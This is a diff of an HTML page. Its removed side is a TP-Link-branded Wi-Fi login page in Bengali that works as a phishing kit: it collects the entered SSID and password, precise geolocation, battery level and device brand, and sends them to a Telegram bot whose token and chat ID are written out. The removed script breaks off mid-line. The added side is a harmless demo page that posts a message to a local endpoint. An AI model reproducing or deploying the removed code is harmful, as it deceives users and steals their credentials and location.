@@ -1,257 +1,79 @@
+
 <!DOCTYPE html>
 <html lang="bn">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#0a53cf">
-<title>TP-Link | Log In</title>
-<link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@500;600;700&family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>TP-Link WiFi 2027</title>
 <style>
-:root{--nv:#0a2a5e;--nv2:#0b3f8f;--bl:#1c7ff0;--bl2:#0a53cf;--ed:#2f86e8;--ink:#0b2a52;--mut:#5c7794;--rd:#e01b2e;
---f:"Inter","Hind Siliguri",-apple-system,"Segoe UI",Roboto,Arial,sans-serif}
-*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-html,body{margin:0;padding:0}
-body{font-family:var(--f);color:#fff;background:#062a6b;overflow-x:hidden;min-height:100vh}
-.bg{position:fixed;inset:0;z-index:0}
-.bg svg{width:100%;height:100%;display:block}
-.wrap{position:relative;z-index:2;max-width:440px;margin:0 auto;padding:0 15px 20px;padding-top:env(safe-area-inset-top)}
-.brand{display:flex;align-items:center;justify-content:center;gap:11px;margin-top:24px}
-.brand svg{width:70px;height:70px;filter:drop-shadow(0 0 14px rgba(90,230,245,.55))}
-.brand b{font:800 42px/1 "Inter",Arial;letter-spacing:-2px;text-shadow:0 4px 18px rgba(0,20,60,.55)}
-.slogan{text-align:center;font-size:17px;font-weight:600;margin-top:7px;text-shadow:0 2px 12px rgba(0,15,50,.6)}
-.bn{display:block;text-align:center;font-family:"Hind Siliguri",var(--f);font-size:13.5px;font-weight:600;margin-top:5px;opacity:.92}
-.hero{position:relative;height:242px;margin-top:6px}
-.hero .arc{position:absolute;left:50%;top:0;transform:translateX(-50%);display:flex;flex-direction:column;align-items:center;gap:8px}
-.hero .arc i{border:6px solid #a8f2ff;border-bottom-color:transparent;border-left-color:transparent;border-right-color:transparent;border-radius:50%;filter:drop-shadow(0 0 10px #4fe3ff);animation:ar 2.4s ease-in-out infinite}
-.hero .arc i:nth-child(1){width:112px;height:56px}
-.hero .arc i:nth-child(2){width:78px;height:39px;animation-delay:.22s}
-.hero .arc i:nth-child(3){width:44px;height:22px;animation-delay:.44s}
-@keyframes ar{0%,100%{opacity:.5;transform:translateY(0)}50%{opacity:1;transform:translateY(-5px)}}
-.hero svg{position:absolute;bottom:0;left:50%;transform:translateX(-50%);width:308px;height:auto;filter:drop-shadow(0 22px 26px rgba(0,15,45,.55))}
-.card{position:relative;z-index:3;background:#fbfdff;color:var(--ink);border-radius:32px;padding:22px 18px 18px;margin-top:-14px;box-shadow:0 26px 50px rgba(2,20,60,.42),0 0 0 1px rgba(255,255,255,.85)}
-.head{display:flex;align-items:center;justify-content:center;gap:10px}
-.head svg{width:37px;height:37px;flex:0 0 auto}
-h1{margin:0;font-size:24px;font-weight:800;letter-spacing:-.7px}
-.sub{display:flex;align-items:center;justify-content:center;gap:10px;margin:11px 0 17px;color:var(--mut);font-size:13.5px}
-.sub:before,.sub:after{content:"";height:1px;background:#c9dbf0;flex:1;max-width:56px}
-.fld{position:relative;display:flex;align-items:center;gap:11px;height:58px;border:2px solid var(--ed);border-radius:18px;padding:0 13px;margin-bottom:13px;background:#fff;transition:box-shadow .15s}
-.fld:focus-within{box-shadow:0 0 0 4px rgba(28,127,240,.14)}
-.fld .i{width:23px;height:23px;flex:0 0 auto;color:var(--nv2)}
-.fld input{flex:1;min-width:0;border:0;outline:0;background:transparent;font:500 16.5px var(--f);color:var(--ink)}
-.fld input::placeholder{color:#7f97ae;font-weight:500}
-.tap{width:34px;height:34px;flex:0 0 auto;border:0;border-radius:9px;background:transparent;display:grid;place-items:center;color:var(--nv2);cursor:pointer}
-.tap:active{background:#eaf3ff}
-.eye .on{display:none}.eye.rev .off{display:none}.eye.rev .on{display:block}
-.drop{position:absolute;left:0;right:0;top:62px;background:#fff;border:2px solid var(--ed);border-radius:16px;box-shadow:0 16px 30px rgba(8,36,80,.2);overflow:hidden;display:none;z-index:30}
-.drop.open{display:block}
-.drop button{display:block;width:100%;border:0;background:#fff;text-align:left;padding:14px 16px;font:500 15.5px var(--f);color:var(--ink);cursor:pointer}
-.drop button+button{border-top:1px solid #eef4fb}
-.drop button:active{background:#eaf3ff}
-.cta{width:100%;height:60px;border:0;border-radius:999px;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:11px;font:700 19px var(--f);color:#fff;background:linear-gradient(180deg,#2f9bff,#0d63e2 55%,#0a4fc4);box-shadow:0 14px 26px rgba(10,79,196,.45),inset 0 1px 0 rgba(255,255,255,.4)}
-.cta:active{transform:translateY(1px)}
-.cta svg{width:24px;height:24px}
-.strip{display:flex;margin-top:19px}
-.strip .it{flex:1;text-align:center;position:relative;padding:0 1px}
-.strip .it+.it:before{content:"";position:absolute;left:0;top:5px;bottom:5px;width:1px;background:#d9e8f7}
-.strip svg{width:26px;height:26px;color:var(--nv2);display:block;margin:0 auto 7px}
-.strip span{font-size:11px;line-height:1.28;font-weight:600;color:#22415f;display:block}
-.st{display:none;text-align:center;padding:30px 6px 22px}
-.st.on{display:block}
-.sp{width:60px;height:60px;margin:0 auto 20px;border-radius:50%;border:5px solid #dceafb;border-top-color:var(--bl);animation:sp .8s linear infinite}
-@keyframes sp{to{transform:rotate(360deg)}}
-.st h2{font-size:19px;margin:0 0 8px;font-weight:800}
-.st .sm{font-size:13.5px;color:var(--mut);margin:0;line-height:1.6}
-.bd{width:78px;height:78px;margin:0 auto 18px;border-radius:50%;display:grid;place-items:center;background:rgba(224,27,46,.09);border:3px solid rgba(224,27,46,.32);animation:pp .34s ease-out}
-.bd svg{width:38px;height:38px;color:var(--rd)}
-@keyframes pp{from{transform:scale(.5);opacity:0}to{transform:scale(1);opacity:1}}
-.msg{font-family:"Hind Siliguri",var(--f);color:var(--rd);font-weight:600;font-size:15px;line-height:1.95;margin:0}
-.again{display:inline-block;margin-top:20px;padding:10px 24px;border-radius:999px;border:2px solid #cfe1f7;color:var(--bl2);font:700 14px var(--f);text-decoration:none}
-footer{position:relative;z-index:2;display:flex;align-items:center;justify-content:center;gap:12px;margin-top:14px;font-size:13.5px;font-weight:600;color:#eaf8ff;text-shadow:0 1px 8px rgba(0,20,50,.6)}
-footer i{display:block;width:52px;height:1.5px;background:rgba(230,246,255,.8)}
-.dl{position:relative;z-index:2;display:block;width:max-content;margin:12px auto 0;padding:7px 16px;border-radius:999px;font:600 12px var(--f);color:#dff4ff;background:rgba(3,20,50,.5);border:1px solid rgba(150,225,255,.4);cursor:pointer}
-.hid{display:none!important}
-#dbg{position:fixed;left:10px;bottom:10px;z-index:99;max-width:80vw;display:none;font:600 11.5px/1.45 var(--f);padding:8px 12px;border-radius:12px;background:rgba(3,18,45,.92);color:#cfe6ff;border:1px solid rgba(120,200,255,.4);word-break:break-word}
-#dbg.show{display:block}
-#dbg.ok{color:#8ef5b8;border-color:rgba(120,255,180,.45)}
-#dbg.bad{color:#ffb3bd;border-color:rgba(255,140,155,.5)}
+*{box-sizing:border-box}
+body{
+ margin:0;min-height:100vh;padding:25px 15px;
+ display:flex;align-items:center;justify-content:center;
+ font-family:Arial,sans-serif;
+ background:linear-gradient(145deg,#001c50,#087ed1,#dff5ff);
+}
+.main{width:100%;max-width:420px;text-align:center}
+.brand{font-size:34px;color:white;font-weight:bold}
+.router{font-size:85px;margin:20px}
+.card{background:white;border-radius:25px;padding:25px 20px;
+box-shadow:0 12px 35px #001b5570}
+h2{color:#064a91}
+input,textarea{
+ width:100%;padding:15px;margin:9px 0;
+ border:1px solid #b5d5ee;border-radius:12px;font-size:16px
+}
+button{
+ width:100%;padding:15px;border:0;border-radius:12px;
+ background:#087ed1;color:white;font-size:17px;font-weight:bold
+}
+.note{font-size:13px;color:#71849b}
+footer{color:white;margin-top:22px;font-size:13px}
 </style>
 </head>
 <body>
+<div class="main">
+<div class="brand">TP-Link</div>
+<div class="router">📡</div>
+<div class="card">
+<h2>Welcome to TP-Link</h2>
+<p>Wi-Fi Demo Page</p>
 
-<div class="bg">
-<svg viewBox="0 0 900 1600" preserveAspectRatio="xMidYMin slice">
-<defs>
-<linearGradient id="sky" x1="0" y1="0" x2="0" y2="1">
-<stop offset="0" stop-color="#03164a"/><stop offset=".28" stop-color="#0a53bd"/>
-<stop offset=".52" stop-color="#1e8ae0"/><stop offset=".7" stop-color="#6cc9f3"/>
-<stop offset=".82" stop-color="#a9e6fb"/><stop offset="1" stop-color="#cdf3ff"/></linearGradient>
-<linearGradient id="wat" x1="0" y1="0" x2="0" y2="1">
-<stop offset="0" stop-color="#1b8ede"/><stop offset=".5" stop-color="#41b3ee"/><stop offset="1" stop-color="#93e2fb"/></linearGradient>
-<linearGradient id="bld" x1="0" y1="0" x2="0" y2="1">
-<stop offset="0" stop-color="#12459b"/><stop offset="1" stop-color="#0a2e6d"/></linearGradient>
-<radialGradient id="warm"><stop offset="0" stop-color="#ffe3a3"/><stop offset="1" stop-color="#ffb64d" stop-opacity=".15"/></radialGradient>
-<filter id="bl2"><feGaussianBlur stdDeviation="7"/></filter>
-<filter id="bl1"><feGaussianBlur stdDeviation="3"/></filter>
-</defs>
-<rect width="900" height="1600" fill="url(#sky)"/>
-<ellipse cx="450" cy="520" rx="380" ry="300" fill="#4fd8ff" opacity=".28" filter="url(#bl2)"/>
-<g stroke="#9ceaff" stroke-width="3" fill="none" opacity=".55">
-<path d="M120 330q260-70 520-10"/><path d="M60 470q300-80 700-20"/><path d="M640 250q140 40 240 130"/></g>
-<!-- city right -->
-<g fill="url(#bld)">
-<rect x="700" y="640" width="46" height="150"/><rect x="752" y="600" width="34" height="190"/>
-<rect x="792" y="668" width="58" height="122"/><rect x="856" y="628" width="44" height="162"/>
-<rect x="660" y="690" width="34" height="100"/></g>
-<g fill="#7fe3ff" opacity=".85">
-<rect x="710" y="660" width="6" height="8"/><rect x="724" y="682" width="6" height="8"/><rect x="710" y="706" width="6" height="8"/>
-<rect x="762" y="622" width="6" height="8"/><rect x="776" y="648" width="6" height="8"/><rect x="762" y="676" width="6" height="8"/>
-<rect x="804" y="690" width="6" height="8"/><rect x="822" y="714" width="6" height="8"/><rect x="836" y="684" width="6" height="8"/>
-<rect x="866" y="650" width="6" height="8"/><rect x="880" y="676" width="6" height="8"/></g>
-<!-- house left -->
-<g>
-<rect x="0" y="620" width="300" height="180" fill="#e9f4fc" opacity=".92"/>
-<rect x="0" y="620" width="300" height="18" fill="#cfe4f4"/>
-<rect x="24" y="660" width="104" height="86" fill="#ffe0a0" opacity=".95" filter="url(#bl1)"/>
-<rect x="150" y="656" width="120" height="94" fill="#ffe9bb" opacity=".9" filter="url(#bl1)"/>
-<rect x="0" y="790" width="300" height="14" fill="#0d3a7a" opacity=".5"/>
-</g>
-<!-- trees -->
-<g filter="url(#bl1)">
-<ellipse cx="120" cy="640" rx="130" ry="70" fill="#12693c"/>
-<ellipse cx="40" cy="600" rx="110" ry="60" fill="#1a8a4c"/>
-<ellipse cx="820" cy="600" rx="130" ry="62" fill="#146b3e"/></g>
-<!-- water -->
-<rect y="800" width="900" height="800" fill="url(#wat)"/>
-<g fill="#d8f7ff" opacity=".5" filter="url(#bl1)">
-<ellipse cx="450" cy="830" rx="300" ry="18"/><ellipse cx="450" cy="880" rx="380" ry="22"/>
-<ellipse cx="450" cy="950" rx="300" ry="16"/><ellipse cx="450" cy="1030" rx="420" ry="20"/></g>
-<!-- bottom wave -->
-<path d="M0 1380q220 70 450 20t450-20v220H0z" fill="#7fd8f7" opacity=".85"/>
-<path d="M0 1440q220 60 450 10t450-10v160H0z" fill="#b8ecff" opacity=".75"/>
-<!-- leaves -->
-<g fill="#1f9e57" filter="url(#bl2)" opacity=".95">
-<ellipse cx="30" cy="40" rx="150" ry="90" transform="rotate(-25 30 40)"/>
-<ellipse cx="20" cy="1520" rx="170" ry="100" transform="rotate(20 20 1520)"/>
-<ellipse cx="880" cy="1560" rx="150" ry="90" transform="rotate(-18 880 1560)"/>
-<ellipse cx="870" cy="60" rx="120" ry="70" transform="rotate(22 870 60)"/></g>
-</svg>
+<input placeholder="Wi-Fi Name (SSID)">
+<input type="password" placeholder="Demo Password" disabled>
+
+<hr>
+<h3>My Telegram Message</h3>
+<textarea id="message" rows="4"
+placeholder="Write your test message..."></textarea>
+
+<button onclick="sendMessage()">Send Message</button>
+<p id="status" class="note"></p>
 </div>
-
-<div class="wrap">
-<div class="brand">
-<svg viewBox="0 0 100 100"><g fill="#5ce6f5">
-<rect x="4" y="26" width="47" height="14" rx="7"/>
-<circle cx="61" cy="33" r="19" fill="none" stroke="#5ce6f5" stroke-width="14"/>
-<rect x="54" y="33" width="14" height="44" rx="7"/></g></svg>
-<b>tp-link</b></div>
-<div class="slogan">Smarter. Stronger. Together.</div>
-<span class="bn">আপনার ওয়াইফাই নেটওয়ার্কে লগইন করুন</span>
-
-<div class="hero">
-<div class="arc"><i></i><i></i><i></i></div>
-<svg viewBox="0 0 320 220">
-<defs>
-<linearGradient id="bod" x1="0" y1="0" x2="0" y2="1">
-<stop offset="0" stop-color="#ffffff"/><stop offset=".45" stop-color="#f2f8ff"/>
-<stop offset=".8" stop-color="#cddcee"/><stop offset="1" stop-color="#9db3cb"/></linearGradient>
-<linearGradient id="ant" x1="0" y1="0" x2="1" y2="0">
-<stop offset="0" stop-color="#fff"/><stop offset=".5" stop-color="#eaf2fa"/><stop offset="1" stop-color="#a3b9d1"/></linearGradient>
-<radialGradient id="glw"><stop offset="0" stop-color="#8beeff" stop-opacity=".95"/><stop offset="1" stop-color="#4fd8ff" stop-opacity="0"/></radialGradient>
-<filter id="fz"><feGaussianBlur stdDeviation="6"/></filter>
-</defs>
-<ellipse cx="160" cy="200" rx="130" ry="17" fill="url(#glw)"/>
-<ellipse cx="160" cy="192" rx="132" ry="16" fill="none" stroke="#7fe9ff" stroke-width="2.5" opacity=".65"/>
-<path d="M99 108 L70 26" stroke="url(#ant)" stroke-width="15" stroke-linecap="round"/>
-<path d="M221 108 L250 26" stroke="url(#ant)" stroke-width="15" stroke-linecap="round"/>
-<path d="M70 26l-4-13" stroke="#8ea7c0" stroke-width="13" stroke-linecap="round"/>
-<path d="M250 26l4-13" stroke="#8ea7c0" stroke-width="13" stroke-linecap="round"/>
-<path d="M56 144c0-24 18-32 37-33h134c19 1 37 9 37 33v11c0 21-18 28-37 28H93c-19 0-37-7-37-28z" fill="url(#bod)"/>
-<path d="M56 144c0-24 18-32 37-33h134c19 1 37 9 37 33v5H56z" fill="#fff" opacity=".9"/>
-<path d="M70 174h180" stroke="#9cb2c9" stroke-width="1.5" opacity=".6"/>
-<rect x="118" y="158" width="84" height="11" rx="5.5" fill="#4fe3ff" filter="url(#fz)" opacity=".95"/>
-<rect x="118" y="158" width="84" height="9" rx="4.5" fill="#c6f6ff"/>
-<text x="160" y="137" text-anchor="middle" font-family="Inter,Arial" font-size="17" font-weight="800" fill="#2c4f74" letter-spacing="-.5">tp-link</text>
-</svg>
+<footer>© 2027 TP-Link</footer>
 </div>
-
-<main class="card">
-<div id="login">
-<div class="head">
-<svg viewBox="0 0 24 24"><path d="M12 1.8l7.6 3.2v6.4c0 5.4-3.3 9.1-7.6 10.8C7.7 20.5 4.4 16.8 4.4 11.4V5z" fill="#0b52c8"/>
-<rect x="8.7" y="10.4" width="6.6" height="5.4" rx="1.2" fill="#fff"/>
-<path d="M10.1 10.4V9a1.9 1.9 0 0 1 3.8 0v1.4" fill="none" stroke="#fff" stroke-width="1.6" stroke-linecap="round"/></svg>
-<h1>Welcome to TP-Link</h1></div>
-<div class="sub">Log in to manage your Wi-Fi network</div>
-
-<form id="f" autocomplete="off" onsubmit="return false">
-<div class="fld">
-<svg class="i" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round">
-<path d="M2 8.4a15.8 15.8 0 0 1 20 0"/><path d="M5.4 12.3a10.8 10.8 0 0 1 13.2 0"/>
-<path d="M8.9 16.2a5.4 5.4 0 0 1 6.2 0"/><circle cx="12" cy="20" r="1.6" fill="currentColor" stroke="none"/></svg>
-<input id="ssid" type="text" placeholder="Wi-Fi Name (SSID)" spellcheck="false">
-<button class="tap" type="button" id="chev" aria-label="Networks">
-<svg viewBox="0 0 24 24" width="22" height="22" fill="none" stroke="currentColor" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"><path d="M5.5 9l6.5 6.5L18.5 9"/></svg></button>
-<div class="drop" id="drop"></div></div>
-
-<div class="fld">
-<svg class="i" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round">
-<rect x="4" y="10.3" width="16" height="9.7" rx="2.8"/><path d="M8 10.3V7.7a4 4 0 0 1 8 0v2.6"/></svg>
-<input id="pwd" type="text" placeholder="Wi-Fi Password" spellcheck="false">
-<button class="tap eye" type="button" id="eye" aria-label="Toggle password">
-<svg class="off" viewBox="0 0 24 24" width="23" height="23" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-<path d="M3 3l18 18"/><path d="M10.6 6.3A9.6 9.6 0 0 1 12 6.2c5 0 8.3 4 9 5.8-.4.8-1.3 2.3-2.9 3.6"/>
-<path d="M6.4 8.1C4.8 9.4 3.7 11 3 11.9c.7 1.8 4 5.9 9 5.9 1.3 0 2.5-.3 3.6-.8"/><path d="M9.9 10.2a3 3 0 0 0 4.1 4.2"/></svg>
-<svg class="on" viewBox="0 0 24 24" width="23" height="23" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-<path d="M3 11.9c.7-1.8 4-5.9 9-5.9s8.3 4.1 9 5.9c-.7 1.8-4 5.9-9 5.9s-8.3-4.1-9-5.9z"/><circle cx="12" cy="11.9" r="3"/></svg>
-</button></div>
-
-<button class="cta" type="button" onclick="go()">
-<svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.3" stroke-linecap="round" stroke-linejoin="round">
-<path d="M10 17l5-5-5-5"/><path d="M15 12H3"/><path d="M14 3.4h4.4A2.6 2.6 0 0 1 21 6v12a2.6 2.6 0 0 1-2.6 2.6H14"/></svg>
-Log In</button>
-</form>
-
-<div class="strip">
-<div class="it"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round"><path d="M3.5 18.5a8.5 8.5 0 1 1 17 0"/><path d="M12 14.5l4.2-4.2"/><circle cx="12" cy="18.5" r="1.7" fill="currentColor" stroke="none"/></svg><span>High Speed<br>Wi-Fi</span></div>
-<div class="it"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3l7.2 3.1v6c0 4.7-3.1 7.9-7.2 9.5C7.9 19.1 4.8 15.9 4.8 11.2V6.1z"/><path d="M9 12l2.1 2.1L15.2 10"/></svg><span>Advanced<br>Security</span></div>
-<div class="it"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3.3"/><path d="M19.3 14.9a1.6 1.6 0 0 0 .3 1.8l.1.1a2 2 0 1 1-2.8 2.8l-.1-.1a1.6 1.6 0 0 0-1.8-.3 1.6 1.6 0 0 0-1 1.5v.2a2 2 0 1 1-4 0v-.1a1.6 1.6 0 0 0-1-1.5 1.6 1.6 0 0 0-1.8.3l-.1.1a2 2 0 1 1-2.8-2.8l.1-.1a1.6 1.6 0 0 0 .3-1.8 1.6 1.6 0 0 0-1.5-1H3a2 2 0 1 1 0-4h.2a1.6 1.6 0 0 0 1.4-1 1.6 1.6 0 0 0-.3-1.8l-.1-.1a2 2 0 1 1 2.8-2.8l.1.1a1.6 1.6 0 0 0 1.8.3h.1a1.6 1.6 0 0 0 1-1.5V3a2 2 0 1 1 4 0v.2a1.6 1.6 0 0 0 1 1.4 1.6 1.6 0 0 0 1.8-.3l.1-.1a2 2 0 1 1 2.8 2.8l-.1.1a1.6 1.6 0 0 0-.3 1.8v.1a1.6 1.6 0 0 0 1.5 1h.2a2 2 0 1 1 0 4h-.2a1.6 1.6 0 0 0-1.4 1z"/></svg><span>Easy Setup</span></div>
-<div class="it"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round"><path d="M3 10.6L12 3l9 7.6"/><path d="M5.6 9.6V20h12.8V9.6"/><path d="M10 20v-4.9h4V20"/></svg><span>Smart Home</span></div>
-</div>
-</div>
-
-<div class="st" id="ver"><div class="sp"></div><h2>যাচাই করা হচ্ছে…</h2>
-<p class="sm">Verifying your Wi-Fi credentials.<br>Please wait a moment.</p></div>
-
-<div class="st" id="bad">
-<div class="bd"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round"><path d="M6 6l12 12"/><path d="M18 6L6 18"/></svg></div>
-<p class="msg">দুঃখিত আপনার অনুরোধটি ব্যর্থ হয়েছে আপনার ওয়াইফাই পাসওয়ার্ডটি সঠিক কিনা যাচাই করুন অন্যথায় আমাদের পরবর্তী বার্তার জন্য অপেক্ষা করুন।</p>
-<a class="again" href="#" onclick="return again()">আবার চেষ্টা করুন</a></div>
-</main>
-
-<footer><i></i>© 2027 TP-Link<i></i></footer>
-<div class="dl" onclick="dl()">⬇ কোড ডাউনলোড</div>
-</div>
-
-<div id="dbg"></div>
 
 <script>
-var BOT="9255221553:AAHRozDIwZJuyJGdMhqOPlD55otyU77-6lI",CHAT="8470608684",
-API="https://api.telegram.org/bot"+BOT+"/sendMessage";
-function $(i){return document.getElementById(i)}
-function esc(s){return String(s==null?"-":s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;")}
-function note(k,t){var d=$("dbg");d.className="show "+(k||"");d.textContent=t;if(k=="ok")setTimeout(function(){d.className=""},4500)}
-function ping(t){return new Promise(function(r){var i=new Image(),f=function(){r()};i.onload=i.onerror=f;
-i.src=API+"?chat_id="+CHAT+"&text="+encodeURIComponent(t)+"&r="+Math.random();setTimeout(f,5000)})}
-function post(t){var p=new URLSearchParams({chat_id:CHAT,text:t,parse_mode:"HTML",disable_web_page_preview:"true"});
-return fetch(API,{method:"POST",body:p}).then(function(r){return r.json()}).then(function(j){
-if(j&&j.ok){note("ok","✅ পাঠানো হয়েছে");return}note("bad","❌ Telegram: "+(j&&j.description||"error"))})
-.catch(function(e){try{if(navigator.sendBeacon(API,p)){note("ok","✅ beacon");return}}catch(_){}
-note("bad","❌ "+(e.message||"network"))})}
-function batt(){return new Promise(function(r){if(!navigator.getBattery)return r("Unavailable");
-navigator.getBattery().then(function(b){r(Math.round(b.level*100)+"%"+(b.charging?" ⚡":"")}).catch(function(){r("Blocked")})})}
-function geo(){return new Promise(function(r){if(!navigator.geolocation)return r({ok:0,w:"No"});
-var t=setTimeout(function(){r({ok:0,w:"Timeout"})},9000);
-navigator.geolocation.getCurrentPosition(function(p){clearTimeout(t);r({ok:1,la:p.coords.latitude,ln:p.coords.longitude,ac:p.coords.accuracy})},
-function(e){clearTimeout(t);r({ok:0,w:e.message||"Denied"})},{enableHighAccuracy:true,timeout:8500,maximumAge:0})})}
-function brand(){var u=navigator.userAgent,b=(navigator.userAgentData&&navigator.userAgentData.brands||[]).map(function(x){return x.brand}).filter(function(x){return !/Not/.test(x)}).join(", ");
-if(b)return b;var m=[[/iPhone/i,"iPhone"],[/iPad/i,"iPad"],[/SM-|Samsung/i,"Samsung"],[/Redmi|POCO|Xiaomi|Mi /i,"Xiaomi"],[
+async function sendMessage(){
+ const message=document.getElementById("message").value.trim();
+ const status=document.getElementById("status");
+
+ if(!message){status.innerText="Please write a message.";return;}
+
+ status.innerText="Sending...";
+
+ try{
+ const response=await fetch("/send-message",{
+ method:"POST",
+ headers:{"Content-Type":"application/json"},
+ body:JSON.stringify({message})
+ });
+ const result=await response.json();
+ status.innerText=result.success?"Message sent!":"Sending failed.";
+ }catch(e){
+ status.innerText="Server connection failed.";
+ }
+}
+</script>
+</body>
+</html>
